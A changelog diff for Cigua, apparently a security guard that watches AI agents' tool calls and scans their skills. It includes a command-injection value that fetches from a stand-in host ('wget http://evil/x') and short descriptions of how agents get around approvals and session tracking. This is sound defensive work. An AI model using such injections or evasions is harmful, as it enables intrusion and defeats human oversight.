@@ -21,12 +21,137 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 - The false alarms of CG-PI-003 on ordinary emails and tool responses come from one of the two third-party models of ml-detectors, ProtectAI's, not from a rule of Cigua ([report](bench/reports/2026-12-29-tool-content-false-alarms.md)). On held-out halves, scored once, 0.5.0 flags 19 of 30 emails and catches 256 of 340 plain attacks and 340 of 340 with override wording. **No default changed**: every threshold and combination tried loses the attacks or flags other ordinary text. `docs/known-gaps.md` says what to set where this hurts.
 - `hack/bench/content_split.py` splits the tool-content suites by email, tool response and request, and puts attacks into ordinary emails.
 
+### Added (attacks that claim an approval or explain their arguments, 2026-12-29)
+
+- The AgentDojo harness has `adaptive_prior_approval` and
+  `adaptive_explains_args`, and the model-free replay takes `--attack`. An
+  ARTEX-style chain (planted text, fetch, pipe to a shell) is a guard
+  regression test. ADR-0016 cites MetaGrail.
+
+### Added (a measurement of flow control for the release bar, 2026-12-29)
+
+- `hack/eval/flow-release/` runs scripted agents through the local guard in
+  monitor, approve and strict, in both match modes, and with no guard: its own
+  incident scenarios with a control each, twelve incidents of ROGUE-AI Bench,
+  an approval that a shortcut tool can go around, ordinary tasks with an
+  informed approver, and a check that every attempted call has one decision.
+  The protocol was committed before the first run through the guard.
+- The first measurement is in `bench/reports/2026-12-30-flow-release.md`. Of
+  27 attacks, all with a side effect with no guard, one still has it under
+  `approve` or `strict` in the default match mode, so the release gate's first
+  line is not met; the roadmap rows say what is left. Run again once approvals
+  carried their sources: 57 of the 64 the approver read in `taint` mode name
+  one, and no attack or task result moved.
+
+### Changed (the first-run guide says what flow control does not do, 2026-12-29)
+
+- The runtime-guard page and the agent guide say that `flow.mode: monitor`
+  enforces nothing of flow control, what still applies under it, and what
+  happens to a held call when nobody answers, the approval expires or it cannot
+  be asked for.
+
+### Fixed (a refused reply recorded one decision for several tool calls, 2026-12-29)
+
+- A request or reply with several tool calls from an identity no `AgentPolicy`
+  covers was refused with a decision for the first call only. Each call now has
+  its own `CG-AG-004` decision, so the decision log holds every call that was
+  asked for.
+
+### Fixed (a flow hit offered a person a call the policy does not allow, 2026-12-29)
+
+- With `defaultAction: block`, a call no allow rule names was held for
+  approval instead of refused when flow control hit it, or when it was outside
+  the declared plan. An approver could then release a tool the `AgentPolicy`
+  does not allow. Such a call is now blocked, with `CG-AG-002`.
+
+### Added (the local guard can decide a held call, 2026-12-29)
+
+- `cigua guard --local --api-listen` serves approvals and decision search on a
+  second loopback port, to approver and query keys only, and `--store-dir`
+  keeps every decision, allowed ones included. Before, a call held on the
+  local guard could not be approved
+  ([runtime guard](docs/runtime-guard.md#deciding-a-held-call-on-the-local-guard),
+  [ADR-0091](docs/adr/0091-approvals-on-the-local-guard.md)).
+- With that listener, a tool call that names its port is blocked in every flow
+  mode, so that an agent does not approve its own held call through a tool.
+  The approver key is still what protects the approval: on one operating system
+  user that is weaker than a separate reviewer.
+
+### Fixed (benchmarks counted a detector that was down as a detection, 2026-12-29)
+
+- **`cigua bench guard` scored a call that was blocked because a detector was down as a catch and printed 0 errors.** An answer reached while a detector, an extractor, the policy engine or a state store had failed is now an error, in no count, also on a route that fails open and in a setup step ([errors](docs/bench.md#errors)).
+- **`bench run`, `bench guard` and `bench scan` exit 1 when a sample was not measured.** `--allow-errors` accepts them. The scorecard lists the first ids (`errored`), the table says how many, and `bench list` has an ERRORS column. Older scorecards load as before; an older `cigua` refuses a card that has the new field.
+- `bench scan`: a scored id that rests only on "could not be read" findings above info severity is an error. It counted as a catch or a false alarm.
+- **Correction of figures given earlier for other tools.** On `scanners-models`, modelscan catches 7 of the 32 attacks it could read and could not read 3 (given before as 10 of 35), and picklescan catches 16 of 33 and could not read 2 (given as 18 of 35). The old figures counted files the tool could not read as catches. In the ModelAudit comparison, by the same counting, picklescan catches 15 with 2 not read (given as 17) and ModelAudit 34 with 1 not read (given as 35). The tools did not change, Bench's counting did. Cigua's scanners left no file of the suite unread: 35 of 35, as before. Both scorecards are recorded again ([the upstream wrappers](docs/bench.md#the-upstream-wrappers)).
+- Removed `bench/scorecards/cigua-guard@unversioned.exp.yaml`, a leftover with one sample, which was an error, and no scores.
+- The nightly script scores the remaining suites after such a run and then fails. The AgentDojo harness no longer counts a call held by a failed detector as an attack stopped: the replay ends, a live run excludes and counts the unit and exits 1, and the reconciliation fails on any detector failure.
+
+### Added (wild skill test, set 1 scored, 2026-12-29)
+
+- [bench/reports/2026-12-29-wild-skills-set-1.md](bench/reports/2026-12-29-wild-skills-set-1.md): the skill check frozen at `b5c44b88` scored one time on Datadog's malicious skills. **11 of 69 unseen skills caught (15.9%)**, 5 of 62 of seen campaigns; all 39 skills of one install-this-first campaign are missed.
+- On the same unseen skills Cisco's skill-scanner catches 21 (22 with data flow), agent-audit 18 and SkillSpector 21 at its gate (38 on any high finding): Cigua is behind each.
+- The protocol changed before any scan: Datadog's label confirms a skill in place of a hand check, tests are left out by name, and addresses link campaigns by a fixed rule. The near-copy measure was fixed before the set was fetched.
+- `hack/eval/wildskills/`: `gather.py`, `campaigns/` and `runset.py` (unpack, layout, a run that refuses a machine with a network, findings without their text), with tests.
+
+### Added (a held tool call says why it was held, 2026-12-29)
+
+- The console's approval card and confirm page show what held the call, the affected arguments, the untrusted content a matching value was first seen in (tool result with tool name and call id, file, agent message or tool definition), what marked the session when a finding did, and what approving does by the tool's class. `GET /v1/approvals` and `cigua approvals list` carry it as `explanation` and `held`. No value and no content is shown; names are cut and escaped ([ADR-0016](docs/adr/0016-agent-information-flow-control.md), amendment 13).
+- Arguments a `sensitive_data` detector reported on a held call are masked in the console and the API. The stored arguments, which the approval is bound to, do not change.
+- New stored data: the flow state keeps, per session and label, the identifiers of up to 64 sources (a tool name or call id is cut at 128 bytes) and the first source of each value, 12,000 values a key in JetStream, where they count against `-flow-store-max-bytes`; past a bound the first stand, the call is held as before and says no source was recorded; a `ToolApproval` keeps the decision and those sources in the annotation `cigua.dev/held` (no CRD change). An older approval says "No detail recorded". Older replicas of a rolling upgrade do not record sources, and one that updates an approval drops its annotation.
+- "Held for approval by an approver." now reads "Held for approval by the AgentPolicy.", and the sentence about a call without a session id is said once.
+- Guide 7 has a step that holds a call by flow control, and docs/console.md shows its card and confirm page; `hack/console-shot.mjs` can click before it pictures.
+
+### Changed (the NATS e2e kills a stream leader only on three nodes, 2026-12-30)
+
+- `hack/e2e/flow-nats.sh` says that its leader-kill step is not run on a cluster of fewer than three nodes, instead of failing on a server that never comes back: on one node a force-deleted NATS server came back with a corrupt stream ([known gaps](docs/known-gaps.md#a-nats-server-force-deleted-on-a-single-node-may-not-come-back)).
+
+### Changed (behaviour on upgrade: one guard by default, and several need a shared flow store, backlog row B302 narrowed, 2026-12-30)
+
+- **The chart's default is now one guard** (`guard.replicas: 1`; it was 2), on the in-memory flow store. A default `helm install` works as before, with one guard and no PodDisruptionBudget.
+- **More than one guard replica, or autoscaling, needs a flow store choice**, or `helm install` and `helm upgrade` stop with a message before anything changes: `guard.flowStore.url` and `guard.flowStore.hmacKeySecret` (your NATS 2.14 or later with JetStream; the chart deploys none), or `guard.flowRouting=accept-split`. A session mark or taint written on one replica was not seen by the other.
+- **If you ran the old default of two**: an upgrade with `--reuse-values` is refused until you choose; without it the release goes to one guard. See [upgrading](docs/compatibility.md#upgrading).
+- `guard.flowStore.backend` is empty by default: jetstream when more than one replica can run and a URL is given, else memory.
+- The install notes of a one-guard release say what a second needs, and those of `guard.flowRouting=accept-split` what it accepts. See [ADR-0041 amendment 11](docs/adr/0041-shared-flow-state.md).
+
+### Fixed (e2e scripts: the next script could find a port in use, 2026-12-29)
+
+- An e2e script killed its background processes and exited without waiting for them, so a script run straight after could not bind (`phase4-guard.sh` after `phase5-agents.sh`, port 50061). Every script now stops them with `stop_pids` (`hack/lib/e2e.sh`), which also stops what a job started: killing a backgrounded shell function left its `kubectl port-forward` holding the port (`state-shared.sh`, `calibration.sh`, `scanner-jobs.sh`).
+
+### Changed (window times on cloud nodes, 2026-12-29)
+
+- `hack/e2e/window-times.sh` also runs on a cluster you made. On three m7i-flex.large nodes (2 vCPU) with two guards and the chart's other defaults, four 513 KB documents at once were all blocked at the 10 s deadline of a body; one at a time all passed in 3.7 s ([operations](docs/operations.md#large-documents)).
+
+### Fixed (a killed NATS server left guards refusing for minutes; two guards on a NATS cluster, backlog row B301 closed, 2026-12-29)
+
+- **A NATS server that went away without closing its connections left every guard connected to it refusing for minutes**: untrusted content blocked and sensitive calls held until the client library gave up on its two-minute pings (4 min 40 s measured, after one server pod was deleted by force). The guard now pings every 2 s and connects again, about 6 s after the server goes.
+- **Guards with the jetstream flow store restarted twice at install** on a new NATS cluster, when a bucket's creation took more than 5 s. They now ask again for up to 60 s, and the chart gives the guard a `startupProbe` of 90 s.
+- New `hack/e2e/flow-nats.sh` runs two guards behind Envoy Gateway with three NATS servers: a session tainted through one guard has its call held by the other, three kills of the stream leader allow nothing that should be held, no server means nothing allowed, and the taint survives a restart of the cluster. It passed on EKS 1.37 with three m7i-flex.large nodes and NATS 2.15.4. The mock LLM answers `#mail` with a `send_email` call.
+
+### Fixed (the shared flow store under concurrent requests, backlog row B302 narrowed, 2026-12-29)
+
+- **Requests that record into one key no longer fail against each other.** With `guard.flowStore.backend: jetstream`, requests of one agent without a session id (or of one session) swapped the same key in turn, and one that lost 32 times in a row failed: at 16 clients 7 to 10% of records, at 64 clients 32 to 44%, each failing closed (untrusted content blocked). A replica now writes a key for one request at a time and applies all that wait in one write, and a lost swap waits before it tries again ([ADR-0041 amendment 9](docs/adr/0041-shared-flow-state.md#amendment-9-2026-12-29-a-key-is-written-once-for-the-changes-that-wait-on-it-b302)).
+- **The load generator's `-agents` named the agent in an attribute the guard does not read**, so every request went to one key and the published laptop numbers measured only that. `docs/operations.md` has new numbers from three separate nodes, and `hack/e2e/flow-load.sh` repeats them.
+
+### Changed (A2A renewals write the owner's indexes once per slack, backlog row B482 closed, 2026-12-29)
+
+- With the JetStream flow store, an A2A binding that its owner keeps using no longer rewrites both counted indexes (up to 160 KB at 10,000 bindings) on each use. An expired binding that was renewed now counts against the owner's bound for up to ttl/40 longer.
+
 ### Added (fix round 4 of the skill check is scored, 2026-12-29)
 
 - [bench/reports/2026-12-29-malskillbench-round-4.md](bench/reports/2026-12-29-malskillbench-round-4.md): the skill check frozen at `b5c44b88` (rules SHA-256 `31465823...2cde85`) and scored one time on MalSkillBench's held-out half. **Harm in code: 689 of 975 attacks caught (589 before; Cisco's skill-scanner with data flow 630, agent-audit 773)**; generated attacks 1,071 of 1,620 (66.1%, 971 before); wild attacks 61 of 110, unchanged; safe skills flagged 87 of 1,952 (4.5%, 127 before). It is the fourth look at that half, and weaker evidence than each before it.
 - **The aim of 1 in 100 published skills is missed on two new sets:** 24 of 662 skills from 40 repositories fail the gate (3.6%, 20 false alarms; the rules before fail 25), and 33 of 1,438 skills of SkillHub (2.3%, 17 false alarms; a lower bound, as the set leaves out skills that need an account or a key). The fewer false alarms on the benchmark did not carry over. B667 stays open.
 - A first freeze of the same day was withdrawn after 660 of 7,321 skills had been scanned; its answers were not read ([PROTOCOL.md](hack/eval/malskillbench/PROTOCOL.md)).
 - `hack/eval/malskillbench/skills.py`: `score --no-indicators` measures the rules without the feed; `published` takes several `--seen` outputs and `--seen-table` for the contents of earlier sets; `skillhub` fetches the set of `PROTOCOL-skillhub.md`.
+
+### Changed (a command injection is recognised by its form; coraza-crs 0.11.0, 2026-12-29)
+
+- A value that ends a command line and adds a command is `CG-CODE-001` whatever program it names, also in a tool call, where `{"host": "127.0.0.1; wget http://evil/x"}` passed before: `plugins/coraza-detector/detector/shellform.go` reads separators, substitutions and line breaks in every quoting, under percent codes and string escapes, and names hidden by quotes, `${IFS}`, braces, wildcards or a slice of a variable ([ADR-0090](docs/adr/0090-command-injection-by-form.md)). It replaces the pattern of 0.10.0. Arguments declared as a command or a program, and the text of a file, are not read by it.
+- On 180 published command injection flaws that nothing here had seen, sent as tool calls, the guard blocks 127 of 179 (70.9%, 98 before); on the injection strings of FuzzDB's held-out half 36 of 45 (20 before). The whole FuzzDB half, most of it bare program names, goes from 105 to 116 of 499. On 738 ordinary values with shell characters the new reader reports 5 ([report](bench/reports/2026-12-29-external-suites.md#round-3-command-injection-by-its-form-coraza-crs-0110)).
+- **Behaviour change:** a whole command line in an argument with a neutral name (`value`, `step`) is now blocked. Name the argument `command`, or set `CG-CODE-001` to `flag` for that tool.
+
+### Added (command injection suites)
+
+- Suites `nuclei-cmdi-dev` and `-held` and `arg-values-dev` and `-held`, built by `hack/bench/pinned_files.py` from files pinned one by one; `hack/bench/cmdi_parts.py` cuts FuzzDB's list by the kind of row.
 
 ### Changed (roadmap: flow control has a release bar)
 
@@ -35,6 +160,20 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 ### Added (a second fresh set for the skill false-alarm count, written before any skill was read)
 
 - `hack/eval/malskillbench/PROTOCOL-skillhub.md` fixes how SkillHub (2,396 skills from 118 repositories, published with the Skill2Env paper, arXiv 2612.31936) is scanned once after the fix round 4 freeze: seen repositories and contents are removed first, every flagged skill is read and classed, and the rate is quoted as a lower bound because the set leaves out skills that need an account or a key.
+
+### Changed (Python programs in tool calls: more ordinary Python is followed, 2026-12-29)
+
+- The reader now follows command lines (`sys.argv`, `argparse`, `optparse`), `super()`, what a library object was told, network answers, names that do not exist, module specs, fold comments, and values kept in containers, dataclasses, enumerations, tasks, heaps, `os.environ` and mock objects.
+- **Ordinary Python blocked, on 517 files of 90 packages nobody had read: 106 (20.5%), where the reader before blocks 117 (22.6%). The target of under 5% is missed** ([report](bench/reports/2026-12-29-external-suites.md#round-3-ordinary-python-in-tool-calls)). On the files used to develop this the reader flags 46 of 302 where it flagged 50, and 97 of 575 where it flagged 128.
+- `hack/bench/fetch-datasets.sh` fetches `pypi-files-dev-2` and `pypi-files-held-2`.
+- No program of RedCode's development half that was caught is lost (600 of 731 not harmless before and after).
+- Harmful programs that passed before no longer do: of 1,955 generated ones (a harmful value carried through one construct to one use) 216 passed, now 7. The rest go through an unknown package ([known gaps](docs/known-gaps.md#programs-in-tool-calls)).
+- The reader's budget is larger, which files with many methods need: a program made to exhaust it takes about 1.8 times the processor time of before.
+
+### Fixed (Python programs in tool calls: reading time, 2026-12-29)
+
+- A long row of signs (`x = -----…1`) took time in the square of its length to parse, up to 0.6 s for 60,000 of them. Now 14 ms.
+- `TestPythonBounds` no longer depends on seconds of the clock, which failed on a busy machine. It compares the processor time of two lengths of each shape of program and checks that the work stays within the reader's budget.
 
 ### Changed (a Python program in a tool call is judged by what it does; coraza-crs 0.10.0, 2026-12-29)
 
@@ -69,6 +208,28 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 
 - **`cigua ci` printed it on stdout and in the GitHub step summary, and every scan took three lines for it.** It is now one `note:` line on stderr, once per run however many skills and paths there are, for `scan`, `ci`, `attest scan` and `skill evaluate`. It is in no report, is no finding and does not change the exit code. `--no-indicators` on `scan` and `ci` removes it ([ADR-0086](docs/adr/0086-skill-indicator-feed.md)).
 - With a feed, a scan of several paths counts the skills of all of them. It said "1 skill compared" for three paths of one skill each.
+
+### Changed (the media e2e runs nightly, 2026-12-29)
+
+- `e2e.yml` has a `multimodal` job: `hack/e2e/phase15-multimodal.sh` with the doc, OCR and ASR extractors and the kind check of their NetworkPolicy. tesseract and espeak-ng are pinned to Ubuntu 24.04's versions; `hack/e2e/media-fetch.sh` gets the Tika jar and the speech model at the checksums the extractor Dockerfiles pin.
+- The spoken-injection sample is also made with espeak-ng, so the audio check runs on Linux. `P15_REQUIRE_AUDIO=1` makes a skipped audio check fail.
+- The kind check asks for 250m CPU for the ASR extractor (the chart asks for 1), so it fits a 2-CPU node, and a failed conformance call now prints FAIL instead of ending the script without a message.
+- The suite passed on 2026-12-29 in an Ubuntu 24.04 container with a kind cluster on an idle 2-CPU AWS machine, spoken injection included. **The job has not run on a GitHub runner.**
+
+### Changed (the chart refuses Istio ambient where any meshed pod would reach ext_proc, 2026-12-29)
+
+- With `networkPolicies.ambient=true`, the render fails when `guard.networkPolicy.scanAPIFrom` is empty or `metricsFromAnySource` is true: the guard's NetworkPolicy would admit HBONE from any pod, ext_proc (9002) included. The message says how to fix it.
+- To install anyway, where an Istio AuthorizationPolicy or `guard.extprocTLS` restricts the guard: `networkPolicies.ambientOpensGuardToAnyMeshPod=true`.
+- Upgrade note: an ambient installation without `scanAPIFrom` needs one of the two before `helm upgrade`.
+- The peers of `scanAPIFrom` and `metricsFrom` still reach every guard port under ambient.
+
+### Added (the gateway's downstream connection as a session source, off by default, 2026-12-29)
+
+- `cigua-guard -session-from-connection` (chart `guard.sessionFromConnection`): one session per downstream connection of the gateway, where no signed claim or session header gave one. Decisions record `session_source: connection` ([ADR-0044 amendment 4](docs/adr/0044-session-identity.md)).
+- The Envoy instance is the address of the ext_proc peer, so two gateway replicas with the same `connection.id` and client port get different sessions. Behind a NAT or a proxy between Envoy and the guard they look like one.
+- The gateway must send the request attributes `connection.id`, `source.address` and `source.port`, and be authenticated. An AgentPolicy with `sessionKeys` never takes the connection.
+- **An agent that controls its connections starts a new session by reconnecting.** Use signed session claims there.
+- Run on 2026-12-29 on a kind cluster on a 2-CPU AWS machine (Kubernetes 1.37.0, standalone Envoy 1.40.2 and Envoy Gateway v1.10.1 with two proxies, `hack/e2e/gateway-inputs.sh`): requests of one connection shared a session, another connection got another, and each proxy's session ids were those recomputed from its pod address. This closes B236.
 
 ### Fixed (a check one detector left out refused text that another had checked, 2026-12-29)
 
